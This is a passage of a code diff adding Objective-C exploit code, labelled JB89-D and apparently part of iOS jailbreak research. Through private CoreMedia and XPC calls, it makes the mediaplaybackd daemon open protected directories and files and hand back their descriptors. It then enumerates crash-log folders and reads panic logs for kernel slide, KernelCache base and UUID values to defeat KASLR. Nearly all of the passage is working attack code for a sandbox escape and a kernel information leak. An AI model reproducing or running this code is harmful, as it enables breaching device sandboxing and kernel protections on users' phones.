+            d89_fBegin  = (d89_fn_begin)dlsym(d89_cm, "FigMemoryOriginBeginEstablishingMemoryRecipientByFillingInXPCMessage1");
+            d89_fComp   = (d89_fn_comp)dlsym(d89_cm, "FigMemoryOriginCompleteEstablishingMemoryRecipientUsingXPCMessage2");
+            d89_fRecip  = (d89_fn_recip)dlsym(d89_cm, "FigMemoryRecipientCreateWithXPCMessage1AndUpdateXPCMessage2");
+            d89_fSetURL = (d89_fn_seturl)dlsym(d89_cm, "FigXPCMessageSetCFURL");
+
+            d89_xConnCreate = (d89_fn_conn_create)dlsym(RTLD_DEFAULT, "xpc_connection_create_mach_service");
+            d89_xSetEH      = (d89_fn_set_eh)dlsym(RTLD_DEFAULT, "xpc_connection_set_event_handler");
+            d89_xResume     = (d89_fn_resume)dlsym(RTLD_DEFAULT, "xpc_connection_resume");
+            d89_xCancel     = (d89_fn_cancel)dlsym(RTLD_DEFAULT, "xpc_connection_cancel");
+            d89_xSendReply  = (d89_fn_send_reply)dlsym(RTLD_DEFAULT, "xpc_connection_send_message_with_reply");
+            d89_xGetVal     = (d89_fn_get_val)dlsym(RTLD_DEFAULT, "xpc_dictionary_get_value");
+            d89_xGetU64     = (d89_fn_get_u64)dlsym(RTLD_DEFAULT, "xpc_dictionary_get_uint64");
+            d89_xSetU64     = (d89_fn_set_u64)dlsym(RTLD_DEFAULT, "xpc_dictionary_set_uint64");
+            d89_xGetI64     = (d89_fn_get_i64)dlsym(RTLD_DEFAULT, "xpc_dictionary_get_int64");
+            d89_xDupFd      = (d89_fn_dup_fd)dlsym(RTLD_DEFAULT, "xpc_dictionary_dup_fd");
+            d89_xGetType    = (d89_fn_get_type)dlsym(RTLD_DEFAULT, "xpc_get_type");
+            d89_xTypeName   = (d89_fn_type_name)dlsym(RTLD_DEFAULT, "xpc_type_get_name");
+            d89_xRetain     = (d89_fn_retain)dlsym(RTLD_DEFAULT, "xpc_retain");
+            d89_xRelease    = (d89_fn_release)dlsym(RTLD_DEFAULT, "xpc_release");
+
+            if (!d89_fBasic || !d89_fSetURL || !d89_xConnCreate || !d89_xSetEH ||
+                !d89_xResume || !d89_xSendReply || !d89_xGetVal || !d89_xDupFd ||
+                !d89_xRetain || !d89_xRelease || !d89_xGetType || !d89_xTypeName) {
+                d89_note(@"JB89-D: FAIL critical symbols missing");
+                d89_dverdict = @"D_FAIL_SYMBOLS";
+                d89_go = NO;
+            } else {
+                d89_note([NSString stringWithFormat:@"JB89-D: symbols ok (begin=%d comp=%d recip=%d setU64=%d getI64=%d cancel=%d)",
+                          (d89_fBegin != NULL), (d89_fComp != NULL), (d89_fRecip != NULL),
+                          (d89_xSetU64 != NULL), (d89_xGetI64 != NULL), (d89_xCancel != NULL)]);
+                if (!d89_xGetI64) {
+                    d89_note(@"JB89-D: WARNING xpc_dictionary_get_int64 unresolved; .ErrorReturn codes will read as local sentinel 6, NOT as success");
+                }
+            }
+        }
+
+        // ── D0b: ONE connection, reused for every path below ────────────────
+        void *d89_conn = NULL;
+        if (d89_go) {
+            d89_conn = d89_xConnCreate("com.apple.coremedia.mediaplaybackd.bytestream.xpc", NULL, 0);
+            if (!d89_conn) {
+                d89_note(@"JB89-D: FAIL xpc_connection_create_mach_service returned NULL");
+                d89_dverdict = @"D_FAIL_XPC_CONN";
+                d89_go = NO;
+            } else {
+                d89_xSetEH(d89_conn, ^(void *d89_ev) { (void)d89_ev; });
+                d89_xResume(d89_conn);
+                d89_note(@"JB89-D: connection up (one connection reused for all paths)");
+            }
+        }
+
+        // ── D0c: three-message handshake, performed ONCE ────────────────────
+        // CONCURRENCY RULE at every send site: a __block reply slot is read ONLY
+        // after dispatch_semaphore_wait returns 0. The semaphore supplies the
+        // happens-before edge. On timeout the handler may still be in flight, so
+        // the slot is never read and a retained reply is deliberately leaked
+        // rather than raced over.
+        //
+        // TYPE RULE at every send site: exactly one xpc_retain per reply, stored
+        // in an INSPECTION slot so the real type can be reported, with a separate
+        // alias set only when xpc_type_get_name() is "dictionary". Only the alias
+        // is ever handed to a Fig* function, and the Fig* call is gated a second
+        // time on the recorded type string. An XPC "error" object is the NORMAL
+        // reply on a sandbox or launchd denial, and handing one to
+        // FigMemoryOriginComplete* aborts the process.
+        if (d89_go) {
+            void *d89_m1 = NULL;
+            if (d89_fBasic(0x2e727031, 0, &d89_m1) == 0 && d89_m1) {
+                dispatch_semaphore_t d89_s1 = dispatch_semaphore_create(0);
+                __block void *d89_insp1 = NULL;   // any type, retained once
+                __block void *d89_dict1 = NULL;   // alias, dictionary ONLY
+                __block NSString *d89_ty1 = @"none";
+                d89_xSendReply(d89_conn, d89_m1, NULL, ^(void *d89_o) {
+                    if (d89_o) {
+                        void *d89_tp = d89_xGetType(d89_o);
+                        const char *d89_n = d89_tp ? d89_xTypeName(d89_tp) : NULL;
+                        if (d89_n) {
+                            NSString *d89_nn = [NSString stringWithUTF8String:d89_n];
+                            if (d89_nn) d89_ty1 = d89_nn;
+                        }
+                        d89_xRetain(d89_o);
+                        d89_insp1 = d89_o;
+                        if (d89_n && strcmp(d89_n, "dictionary") == 0) d89_dict1 = d89_o;
+                    }
+                    dispatch_semaphore_signal(d89_s1);
+                });
+                long d89_w1 = dispatch_semaphore_wait(d89_s1, dispatch_time(DISPATCH_TIME_NOW, 8LL * NSEC_PER_SEC));
+                void *d89_ins1 = (d89_w1 == 0) ? d89_insp1 : NULL;
+                void *d89_r1   = (d89_w1 == 0) ? d89_dict1 : NULL;
+                NSString *d89_rt1 = (d89_w1 == 0) ? d89_ty1 : @"timeout";
+                d89_note([NSString stringWithFormat:@"JB89-D: .rp1 wait=%ld type=%@ usable=%@",
+                          d89_w1, d89_rt1, d89_r1 ? @"YES" : @"NO"]);
+
+                if (d89_r1 && [d89_rt1 isEqualToString:@"dictionary"]) {
+                    void *d89_m2 = NULL;
+                    if (d89_fRecip && d89_fBasic(0x2e727032, 0, &d89_m2) == 0 && d89_m2) {
+                        void *d89_recip = NULL;
+                        d89_fRecip(d89_r1, d89_m2, "mconf", &d89_recip);
+                        dispatch_semaphore_t d89_s2 = dispatch_semaphore_create(0);
+                        __block void *d89_insp2 = NULL;
+                        __block NSString *d89_ty2 = @"none";
+                        d89_xSendReply(d89_conn, d89_m2, NULL, ^(void *d89_o) {
+                            if (d89_o) {
+                                void *d89_tp = d89_xGetType(d89_o);
+                                const char *d89_n = d89_tp ? d89_xTypeName(d89_tp) : NULL;
+                                if (d89_n) {
+                                    NSString *d89_nn = [NSString stringWithUTF8String:d89_n];
+                                    if (d89_nn) d89_ty2 = d89_nn;
+                                }
+                                d89_xRetain(d89_o);
+                                d89_insp2 = d89_o;
+                            }
+                            dispatch_semaphore_signal(d89_s2);
+                        });
+                        long d89_w2 = dispatch_semaphore_wait(d89_s2, dispatch_time(DISPATCH_TIME_NOW, 8LL * NSEC_PER_SEC));
+                        // .rp2's reply feeds no Fig* call; it is inspected and released.
+                        if (d89_w2 == 0) {
+                            d89_note([NSString stringWithFormat:@"JB89-D: .rp2 wait=0 type=%@", d89_ty2]);
+                            if (d89_insp2) d89_xRelease(d89_insp2);
+                        } else {
+                            d89_note(@"JB89-D: .rp2 timed out, reply deliberately leaked");
+                        }
+                        d89_xRelease(d89_m2);
+                    }
+                }
+                if (d89_ins1) d89_xRelease(d89_ins1);
+                d89_xRelease(d89_m1);
+            }
+
+            void *d89_m3 = NULL;
+            if (d89_fBasic(0x2e6f7267, 0, &d89_m3) == 0 && d89_m3) {
+                if (d89_fBegin) d89_fBegin(d89_m3);
+                dispatch_semaphore_t d89_s3 = dispatch_semaphore_create(0);
+                __block void *d89_insp3 = NULL;   // any type, retained once
+                __block void *d89_dict3 = NULL;   // alias, dictionary ONLY
+                __block NSString *d89_ty3 = @"none";
+                d89_xSendReply(d89_conn, d89_m3, NULL, ^(void *d89_o) {
+                    if (d89_o) {
+                        void *d89_tp = d89_xGetType(d89_o);
+                        const char *d89_n = d89_tp ? d89_xTypeName(d89_tp) : NULL;
+                        if (d89_n) {
+                            NSString *d89_nn = [NSString stringWithUTF8String:d89_n];
+                            if (d89_nn) d89_ty3 = d89_nn;
+                        }
+                        d89_xRetain(d89_o);
+                        d89_insp3 = d89_o;
+                        if (d89_n && strcmp(d89_n, "dictionary") == 0) d89_dict3 = d89_o;
+                    }
+                    dispatch_semaphore_signal(d89_s3);
+                });
+                long d89_w3 = dispatch_semaphore_wait(d89_s3, dispatch_time(DISPATCH_TIME_NOW, 8LL * NSEC_PER_SEC));
+                void *d89_ins3 = (d89_w3 == 0) ? d89_insp3 : NULL;
+                void *d89_r3   = (d89_w3 == 0) ? d89_dict3 : NULL;
+                NSString *d89_rt3 = (d89_w3 == 0) ? d89_ty3 : @"timeout";
+                d89_note([NSString stringWithFormat:@"JB89-D: .org wait=%ld type=%@", d89_w3, d89_rt3]);
+
+                if (d89_r3 && [d89_rt3 isEqualToString:@"dictionary"]) {
+                    if (d89_fComp) {
+                        void *d89_origin = NULL;
+                        d89_fComp(d89_r3, &d89_origin);
+                    }
+                    d89_handshake = YES;   // ONLY a dictionary counts as a handshake
+                } else if (d89_ins3) {
+                    d89_note([NSString stringWithFormat:@"JB89-D: .org reply type=%@ is not a dictionary; fComp SKIPPED (it would abort)",
+                              d89_rt3]);
+                }
+                if (d89_ins3) d89_xRelease(d89_ins3);
+                d89_xRelease(d89_m3);
+            }
+            d89_note([NSString stringWithFormat:@"JB89-D: handshake=%@", d89_handshake ? @"OK" : @"FAILED"]);
+            if (!d89_handshake) {
+                d89_dverdict = @"D_HANDSHAKE_FAILED";
+                d89_go = NO;
+            }
+        }
+
+        if (d89_go) {
+            // ── Reusable leak helper: (tag, path) -> int fd, or -1 ───────────
+            // Reuses the single connection; no reconnect per path. The returned
+            // descriptor is owned by the CALLER and must be closed exactly once.
+            // d89_last_err is set on EVERY call so the caller can record the
+            // failure distribution. MERGED SENTINEL SET (see header):
+            //    0      success: a usable descriptor was returned
+            //   -12203  path exists but is forbidden to mediaplaybackd
+            //   -17913  not found, or blocked before the open
+            //    1      XPC reply timed out
+            //    2      reply was not a dictionary (usually an XPC error object)
+            //    3      FigXPCCreateBasicMessage failed
+            //    4      not attempted (stop requested, or peer wedged)
+            //    5      ByteStreamDetails present but dup_fd gave us no fd
+            //    6      no stream and .ErrorReturn unreadable (symbol missing)
+            //    7      no stream AND no .ErrorReturn key in the reply
+            //    8      ByteStreamDetails was not a dictionary (gated, not read)
+            // 0 is reserved for "a descriptor really came back" and is never
+            // written on a failure path: both auditors found that writing it
+            // there turns the -12203 / -17913 split — the measurement this
+            // vector exists to produce — into a wall of fake successes.
+            // The positive sentinels 1..8 cannot collide with a real Fig error
+            // code: those are large negative OSStatus values.
+            int (^d89_leak)(NSString *, NSString *) = ^int(NSString *d89_tag, NSString *d89_path) {
+                d89_last_err = 4;
+                if (isr_stopped()) return -1;
+                if (d89_consec_timeout >= 3) return -1;   // peer wedged; stop asking
+
+                NSURL *d89_url = [NSURL fileURLWithPath:d89_path];   // held strong across the send
+                if (!d89_url) return -1;
+
+                void *d89_msg = NULL;
+                if (d89_fBasic(0x4375726c, 0, &d89_msg) != 0 || !d89_msg) {
+                    d89_last_err = 3;
+                    d89_say([NSString stringWithFormat:@"JB89-D: [%@] FigXPCCreateBasicMessage(Curl) failed", d89_tag], NO);
+                    return -1;
+                }
+                d89_fSetURL(d89_msg, "CreationURL", (void *)(__bridge CFURLRef)d89_url);
+                if (d89_xSetU64) d89_xSetU64(d89_msg, "FileOpenOptions", 0);
+
+                dispatch_semaphore_t d89_sem = dispatch_semaphore_create(0);
+                __block void *d89_slot = NULL;   // dictionary ONLY
+                d89_xSendReply(d89_conn, d89_msg, NULL, ^(void *d89_o) {
+                    if (d89_o) {
+                        void *d89_tp = d89_xGetType(d89_o);
+                        const char *d89_n = d89_tp ? d89_xTypeName(d89_tp) : NULL;
+                        if (d89_n && strcmp(d89_n, "dictionary") == 0) {
+                            d89_xRetain(d89_o);
+                            d89_slot = d89_o;
+                        }
+                    }
+                    dispatch_semaphore_signal(d89_sem);
+                });
+                long d89_w = dispatch_semaphore_wait(d89_sem, dispatch_time(DISPATCH_TIME_NOW, 5LL * NSEC_PER_SEC));
+                d89_xRelease(d89_msg);
+                d89_xpc_calls++;
+
+                if (d89_w != 0) {
+                    // Do NOT read d89_slot here: the handler may still be running.
+                    d89_last_err = 1;
+                    d89_consec_timeout++;
+                    d89_say([NSString stringWithFormat:@"JB89-D: [%@] XPC TIMEOUT (%d consecutive) %@",
+                             d89_tag, d89_consec_timeout, d89_path], NO);
+                    return -1;
+                }
+                d89_consec_timeout = 0;
+
+                void *d89_rp = d89_slot;
+                if (!d89_rp) {
+                    d89_last_err = 2;
+                    d89_say([NSString stringWithFormat:@"JB89-D: [%@] no dictionary reply %@", d89_tag, d89_path], NO);
+                    return -1;
+                }
+
+                void *d89_det = d89_xGetVal(d89_rp, "ByteStreamDetails");
+                if (!d89_det) {
+                    // "cannot read the code" and "there was no code" each get
+                    // their own sentinel instead of silently becoming 0.
+                    if (!d89_xGetI64) {
+                        d89_last_err = 6;
+                        d89_say([NSString stringWithFormat:@"JB89-D: [%@] no-stream, .ErrorReturn UNREADABLE (symbol missing) %@",
+                                 d89_tag, d89_path], NO);
+                    } else {
+                        int64_t d89_err = d89_xGetI64(d89_rp, ".ErrorReturn");
+                        NSString *d89_mean = @"unknown";
+                        if (d89_err == 0) {
+                            d89_last_err = 7;
+                            d89_mean = @"NO_STREAM_AND_NO_ERRCODE";
+                        } else {
+                            d89_last_err = d89_err;
+                            if (d89_err == -12203)      d89_mean = @"EXISTS_BUT_FORBIDDEN";
+                            else if (d89_err == -17913) d89_mean = @"NOT_FOUND_OR_BLOCKED";
+                        }
+                        d89_say([NSString stringWithFormat:@"JB89-D: [%@] no-stream err=%lld (%@) %@",
+                                 d89_tag, (long long)d89_err, d89_mean, d89_path], NO);
+                    }
+                    d89_xRelease(d89_rp);
+                    return -1;
+                }
+
+                // CRASH GATE. ByteStreamDetails is a NESTED value and is about to
+                // be handed to xpc_dictionary_get_uint64 and xpc_dictionary_dup_fd.
+                // libxpc's dictionary accessors begin with a type assertion and
+                // route a non-dictionary into _xpc_api_misuse(), which aborts the
+                // process — the identical failure mode this brief documents for
+                // handing an XPC error object to FigMemoryOriginComplete*.
+                // xpc_dictionary_get_value returns whatever type the peer put
+                // under the key, so the same gate the reply itself passed through
+                // is applied here BEFORE either accessor runs. No "doom" is sent
+                // on this path because ObjectID cannot be read safely; any
+                // daemon-side stream is left for the connection teardown.
+                void *d89_dtp = d89_xGetType(d89_det);
+                const char *d89_dtn = d89_dtp ? d89_xTypeName(d89_dtp) : NULL;
+                if (!d89_dtn || strcmp(d89_dtn, "dictionary") != 0) {
+                    d89_last_err = 8;
+                    d89_say([NSString stringWithFormat:@"JB89-D: [%@] ByteStreamDetails type=%s not a dictionary; xpc_dictionary_* SKIPPED (would abort)", d89_tag, d89_dtn ? d89_dtn : "(null)"], NO);
+                    d89_xRelease(d89_rp);
+                    return -1;
+                }
+
+                uint64_t d89_oid = d89_xGetU64 ? d89_xGetU64(d89_det, "ObjectID") : 0;
+                int d89_fd = d89_xDupFd(d89_det, "FileDescriptor");
+
+                // Close the stream on the daemon side; our dup'd descriptor survives.
+                void *d89_md = NULL;
+                if (d89_fBasic(0x646f6f6d, d89_oid, &d89_md) == 0 && d89_md) {
+                    dispatch_semaphore_t d89_semd = dispatch_semaphore_create(0);
+                    d89_xSendReply(d89_conn, d89_md, NULL, ^(void *d89_o) {
+                        (void)d89_o;
+                        dispatch_semaphore_signal(d89_semd);
+                    });
+                    dispatch_semaphore_wait(d89_semd, dispatch_time(DISPATCH_TIME_NOW, 2LL * NSEC_PER_SEC));
+                    d89_xRelease(d89_md);
+                    d89_xpc_calls++;
+                }
+                d89_xRelease(d89_rp);
+
+                // A details dictionary with no usable FileDescriptor is a FAILURE
+                // and gets its own sentinel, not the SUCCESS bucket: otherwise a
+                // run can print "errcode 0 (SUCCESS) x25" next to "releak 0/25 ok".
+                if (d89_fd < 0) {
+                    d89_last_err = 5;
+                    d89_say([NSString stringWithFormat:@"JB89-D: [%@] ByteStreamDetails present but dup_fd=-1 %@",
+                             d89_tag, d89_path], NO);
+                } else {
+                    d89_last_err = 0;
+                }
+
+                usleep(3000);   // watchdog yield between XPC round trips
+                return d89_fd;
+            };
+
+            // ═══ D1: leak a dirfd per directory and enumerate it ═════════════
+            d89_note(@"JB89-D: --- D1: dirfd leak + fstat + dup + fdopendir + readdir ---");
+
+            NSArray *d89_dirlist = @[
+                @[@"crashrep", @"/private/var/mobile/Library/Logs/CrashReporter"],
+                @[@"diaglogs", @"/private/var/mobile/Library/Logs/CrashReporter/DiagnosticLogs"],
+                @[@"retired",  @"/private/var/mobile/Library/Logs/CrashReporter/Retired"],
+                @[@"vardiag",  @"/private/var/db/diagnostics"],
+                @[@"mlogs",    @"/private/var/mobile/Library/Logs"],
+                @[@"varlogs",  @"/private/var/logs"],
+            ];
+
+            for (NSArray *d89_ent in d89_dirlist) {
+                if (isr_stopped()) break;
+
+                NSString *d89_tag  = d89_ent[0];
+                NSString *d89_path = d89_ent[1];
+
+                int d89_dirfd = d89_leak(d89_tag, d89_path);   // we own this descriptor
+                if (d89_dirfd < 0) {
+                    // Directory-leak failures are reported inline, NOT folded into
+                    // d89_errDist: that distribution is deliberately scoped to the
+                    // D3 re-leak-by-absolute-path experiment, where the split
+                    // between -12203 and -17913 is the measurement.
+                    d89_note([NSString stringWithFormat:@"JB89-D: [%@] NO FD (err=%lld) %@",
+                              d89_tag, (long long)d89_last_err, d89_path]);
+                    continue;
+                }
+                d89_dirfds++;
+
+                struct stat d89_st;
+                memset(&d89_st, 0, sizeof(d89_st));
+                int d89_fr = fstat(d89_dirfd, &d89_st);
+                BOOL d89_isdir = (d89_fr == 0) && ((d89_st.st_mode & S_IFMT) == S_IFDIR);
+                d89_note([NSString stringWithFormat:@"JB89-D: [%@] fd=%d fstat=%d fmt=0%o isdir=%@ %@",
+                          d89_tag, d89_dirfd, d89_fr, (unsigned)(d89_st.st_mode & S_IFMT),
+                          d89_isdir ? @"YES" : @"NO", d89_path]);
+
+                if (!d89_isdir) {
+                    d89_say([NSString stringWithFormat:@"JB89-D: [%@] not S_IFDIR, skipping enumeration", d89_tag], NO);
+                    close(d89_dirfd);           // exactly one close, early exit
+                    continue;
+                }
+
+                // dup BEFORE fdopendir, per the FD LIFECYCLE note at the top.
+                int d89_dupfd = dup(d89_dirfd);
+                if (d89_dupfd < 0) {
+                    int d89_de1 = errno;
+                    d89_say([NSString stringWithFormat:@"JB89-D: [%@] dup failed errno=%d (%s)",
+                             d89_tag, d89_de1, strerror(d89_de1)], NO);
+                    close(d89_dirfd);
+                    continue;
+                }
+
+                // fdopendir() reads from the descriptor's CURRENT offset where
+                // opendir() would rewind first. This fd was opened by another
+                // process, so rewind defensively before handing it over.
+                lseek(d89_dupfd, 0, SEEK_SET);
+
+                DIR *d89_dp = fdopendir(d89_dupfd);
+                if (!d89_dp) {
+                    int d89_e = errno;
+                    close(d89_dupfd);           // ownership never transferred
+                    d89_say([NSString stringWithFormat:@"JB89-D: [%@] fdopendir FAILED errno=%d (%s)",
+                             d89_tag, d89_e, strerror(d89_e)], NO);
+                    close(d89_dirfd);
+                    continue;
+                }
+                // d89_dupfd now belongs to d89_dp. Never close() it, only closedir().
+
+                int d89_dirEntries = 0;
+                int d89_dirHunted  = 0;
+                int d89_dirSubs    = 0;
+                int d89_dirBoth    = 0;
+                int d89_dirOther   = 0;
+                int d89_scanned    = 0;
+                struct dirent *d89_de = NULL;
+
+                // 4000 is a hard stop against a pathological directory; the known
+                // population here is ~102. If it ever trips it is reported, so it
+                // can never silently truncate the answer the way the 40-line cap
+                // did last round.
+                while (d89_scanned < 4000 && (d89_de = readdir(d89_dp)) != NULL) {
+                    // Per-iteration pool: this loop mints several autoreleased
+                    // objects per entry across six directories, and unbounded
+                    // growth on a jetsam-sensitive device loses the enumeration.
+                    @autoreleasepool {
+                        d89_scanned++;
+                        if ((d89_scanned & 63) == 0) {
+                            usleep(500);
+                            if (isr_stopped()) break;
+                        }
+                        if (d89_de->d_name[0] == '.' &&
+                            (d89_de->d_name[1] == '\0' ||
+                             (d89_de->d_name[1] == '.' && d89_de->d_name[2] == '\0'))) continue;
+
+                        NSString *d89_nm = [NSString stringWithUTF8String:d89_de->d_name];
+                        if (!d89_nm) { d89_badnames++; continue; }
+
+                        unsigned d89_dt = (unsigned)d89_de->d_type;
+                        d89_dirEntries++;
+                        d89_entries++;
+                        if (d89_dt == d89_DT_UNKNOWN) d89_unknown_dtype++;
+
+                        NSString *d89_abs = [d89_path stringByAppendingPathComponent:d89_nm];
+                        NSString *d89_why = d89_matchOf(d89_nm);
+                        BOOL d89_isSub = (d89_dt == d89_DT_DIR);
+
+                        // CLASS 1 — the hunted pattern. Emitted individually up to
+                        // the budget, then batch-flushed; never discarded. Split
+                        // HOT / rest so the scarce 25-attempt re-leak budget is not
+                        // spent on bulk Jetsam entries before a panic name is tried.
+                        if (d89_why != nil) {
+                            d89_panic_candidates++;
+                            d89_dirHunted++;
+                            BOOL d89_hotOne = d89_isHot(d89_nm);
+                            if (d89_hotOne) {
+                                if ([d89_candsHi count] < 2048) [d89_candsHi addObject:d89_abs];
+                            } else {
+                                if ([d89_candsLo count] < 2048) [d89_candsLo addObject:d89_abs];
+                            }
+                            d89_hit([NSString stringWithFormat:@"JB89-D: [%@] CANDIDATE%@ match=%@ dtype=%u %@",
+                                     d89_tag, d89_hotOne ? @" HOT" : @"", d89_why, d89_dt, d89_nm]);
+                        }
+
+                        // CLASS 2 — subdirectories. An entry can be both a candidate
+                        // and a subdirectory; it is counted in both classes and the
+                        // overlap is tracked so the totals can actually reconcile.
+                        if (d89_isSub) {
+                            d89_subdirs++;
+                            d89_dirSubs++;
+                            if (d89_why != nil) { d89_both++; d89_dirBoth++; }
+                            if ([d89_subdirAbs count] < 256) [d89_subdirAbs addObject:d89_abs];
+                            d89_hit([NSString stringWithFormat:@"JB89-D: [%@] SUBDIR dtype=%u %@%@",
+                                     d89_tag, d89_dt, d89_nm,
+                                     (d89_why != nil) ? @" (also a candidate)" : @""]);
+                        }
+
+                        // CLASS 3 — the uninteresting remainder. NOT printed per
+                        // entry; folded into a prefix frequency table printed once
+                        // at the end, so every entry is still accounted for in the
+                        // output. This is the specific defect from last round.
+                        if (d89_why == nil && !d89_isSub) {
+                            d89_other++;
+                            d89_dirOther++;
+                            NSString *d89_pfx = d89_prefixOf(d89_nm);
+                            NSString *d89_key = [NSString stringWithFormat:@"%@/%@", d89_tag, d89_pfx];
+                            NSNumber *d89_cur = d89_prefixFreq[d89_key];
+                            d89_prefixFreq[d89_key] = @([d89_cur intValue] + 1);
+                        }
+                    }
+                }
+                closedir(d89_dp);     // closes d89_dupfd, exactly once
+                d89_dp = NULL;
+
+                if (d89_scanned >= 4000) {
+                    d89_note([NSString stringWithFormat:@"JB89-D: [%@] WARNING scan hit the 4000-entry hard stop; directory may be larger",
+                              d89_tag]);
+                }
+
+                d89_dirs++;
+                d89_note([NSString stringWithFormat:@"JB89-D: [%@] TOTAL=%d candidates=%d subdirs=%d both=%d other=%d (readdir scanned %d)",
+                          d89_tag, d89_dirEntries, d89_dirHunted, d89_dirSubs,
+                          d89_dirBoth, d89_dirOther, d89_scanned]);
+
+                close(d89_dirfd);     // the raw leaked fd, closed exactly once
+            }
+
+            // Flush every hunted/subdir line that exceeded the individual budget,
+            // densely batched. Nothing hunted is discarded.
+            if ([d89_huntOverflow count] > 0) {
+                d89_note([NSString stringWithFormat:@"JB89-D: --- %lu hunted/subdir lines past the %d-line individual budget, batch-flushed below (NONE discarded) ---",
+                          (unsigned long)[d89_huntOverflow count], d89_hunt_cap]);
+                NSUInteger d89_ofi = 0;
+                while (d89_ofi < [d89_huntOverflow count]) {
+                    if (isr_stopped()) break;
+                    NSUInteger d89_ofe = d89_ofi + 4;
+                    if (d89_ofe > [d89_huntOverflow count]) d89_ofe = [d89_huntOverflow count];
+                    NSArray *d89_slice = [d89_huntOverflow subarrayWithRange:NSMakeRange(d89_ofi, d89_ofe - d89_ofi)];
+                    d89_note([NSString stringWithFormat:@"JB89-D: batch %@",
+                              [d89_slice componentsJoinedByString:@" || "]]);
+                    d89_ofi = d89_ofe;
+                    if ((d89_ofi % 40) == 0) usleep(2000);
+                }
+            }
+            if (d89_hunt_lost > 0) {
+                d89_note([NSString stringWithFormat:@"JB89-D: WARNING %d hunted/subdir lines exceeded even the 4000-line overflow store and were LOST; enumeration is incomplete",
+                          d89_hunt_lost]);
+            }
+
+            d89_note([NSString stringWithFormat:@"JB89-D: D1 done. dirfds=%d dirs=%d ENTRIES=%d candidates=%d subdirs=%d other=%d",
+                      d89_dirfds, d89_dirs, d89_entries, d89_panic_candidates, d89_subdirs, d89_other]);
+            if (d89_badnames > 0 || d89_unknown_dtype > 0) {
+                d89_note([NSString stringWithFormat:@"JB89-D: D1 caveats: non-UTF8 names=%d DT_UNKNOWN entries=%d (subdir class may undercount)",
+                          d89_badnames, d89_unknown_dtype]);
+            }
+
+            // ═══ D2: prefix frequency table for the uninteresting remainder ══
+            // Printed descending by count. This is what makes the 102-entries /
+            // 40-printed failure impossible: every entry not individually logged
+            // above is in exactly one bucket here.
+            d89_note(@"JB89-D: --- D2: prefix frequency table (all non-candidate, non-subdir entries) ---");
+            NSArray *d89_keys = [[d89_prefixFreq allKeys] sortedArrayUsingComparator:
+                                 ^NSComparisonResult(id d89_a, id d89_b) {
+                int d89_ca = [d89_prefixFreq[d89_a] intValue];
+                int d89_cb = [d89_prefixFreq[d89_b] intValue];
+                if (d89_ca != d89_cb) return (d89_ca > d89_cb) ? NSOrderedAscending : NSOrderedDescending;
+                return [(NSString *)d89_a compare:(NSString *)d89_b];
+            }];
+            int d89_tableLines = 0;
+            int d89_tableSum   = 0;
+            for (NSString *d89_k2 in d89_keys) {
+                int d89_cnt = [d89_prefixFreq[d89_k2] intValue];
+                d89_tableSum += d89_cnt;
+                if (d89_tableLines < 40) {
+                    d89_tableLines++;
+                    d89_note([NSString stringWithFormat:@"JB89-D: prefix %@ x%d", d89_k2, d89_cnt]);
+                }
+            }
+            if ([d89_keys count] > (NSUInteger)d89_tableLines) {
+                d89_note([NSString stringWithFormat:@"JB89-D: (%lu further prefix buckets not printed)",
+                          (unsigned long)([d89_keys count] - (NSUInteger)d89_tableLines)]);
+            }
+            // Bookkeeping smoke test only: the bucket and the counter are
+            // incremented in the same branch, so this is structurally always YES
+            // and must NOT be read as the integrity check.
+            d89_note([NSString stringWithFormat:@"JB89-D: table bookkeeping: covers %d entries; d89_other=%d; match=%@ (structural, cannot fail)",
+                      d89_tableSum, d89_other, (d89_tableSum == d89_other) ? @"YES" : @"NO"]);
+            // The real, falsifiable invariant: every entry lands in exactly one
+            // class once the candidate/subdir overlap is removed. This one CAN
+            // report NO if the classification ever drifts.
+            d89_note([NSString stringWithFormat:@"JB89-D: class reconciliation: entries=%d candidates=%d subdirs=%d other=%d both=%d sum=%d match=%@",
+                      d89_entries, d89_panic_candidates, d89_subdirs, d89_other, d89_both,
+                      d89_panic_candidates + d89_subdirs + d89_other - d89_both,
+                      ((d89_panic_candidates + d89_subdirs + d89_other - d89_both) == d89_entries) ? @"YES" : @"NO"]);
+
+            // ═══ D3: re-leak up to 25 candidates by ABSOLUTE PATH ════════════
+            // mediaplaybackd performs the open under its own profile, so no path
+            // check of ours is involved. JB88 measured 0/20 success on .ips files
+            // by absolute path; this repeats the measurement over the candidate
+            // set that the cap hid last time, HOT names first, and records the
+            // exact .ErrorReturn distribution, which is itself the informative
+            // part. D3 draws on its own reserved line budget, so however long D1
+            // ran, a marker window still gets printed.
+            [d89_cands addObjectsFromArray:d89_candsHi];
+            [d89_cands addObjectsFromArray:d89_candsLo];
+            d89_note([NSString stringWithFormat:@"JB89-D: --- D3: re-leak by absolute path + 256K pread + scan (%lu HOT first, then %lu others, budget 25) ---",
+                      (unsigned long)[d89_candsHi count], (unsigned long)[d89_candsLo count]]);
+
+            NSArray *d89_markers = @[@"Kernel slide",
+                                     @"Kernel text base",
+                                     @"KernelCache slide",
+                                     @"KernelCache base",
+                                     @"Kernel text exec",
+                                     @"Boot session UUID",
+                                     @"Kernel UUID",
+                                     @"iBoot version"];
+
+            // 256 KiB. A panic .ips is a one-line JSON metadata header followed by
+            // a second JSON object whose "panicString" holds the raw paniclog; the
+            // lines emitted by XNU panic_display_kernel_aslr() (osfmk/kern/debug.c)
+            // sit well past 4 KiB, further once the embedded newlines are
+            // JSON-escaped. 25 files x 256 KiB = at most 25 pread syscalls; the
+            // scans that follow are pure memory.
+            const size_t d89_cap = 256 * 1024;
+            uint8_t *d89_buf = (uint8_t *)malloc(d89_cap);
+            if (!d89_buf) {
+                d89_note(@"JB89-D: malloc(256K) failed, skipping D3");
+            } else {
+                for (NSString *d89_fpath in d89_cands) {
+                    if (isr_stopped()) break;
+                    if (d89_releak_tried >= 25) break;
+                    d89_releak_tried++;
+
+                    @autoreleasepool {
+                        NSString *d89_base = [d89_fpath lastPathComponent];
+                        int d89_rfd = d89_leak(d89_base, d89_fpath);
+
+                        NSString *d89_ek = [NSString stringWithFormat:@"%lld", (long long)d89_last_err];
+                        NSNumber *d89_eprev = d89_errDist[d89_ek];
+                        d89_errDist[d89_ek] = @([d89_eprev intValue] + 1);
+
+                        if (d89_rfd < 0) {
+                            continue;   // d89_leak already logged the reason
+                        }
+
+                        // Obtaining a descriptor AT ALL is the result that would
+                        // contradict JB88's 0/20. Recorded BEFORE any read, through
+                        // the reserved emitter, so it can never be filed as a
+                        // failure just because the file turns out to be empty.
+                        d89_releak_fd_ok++;
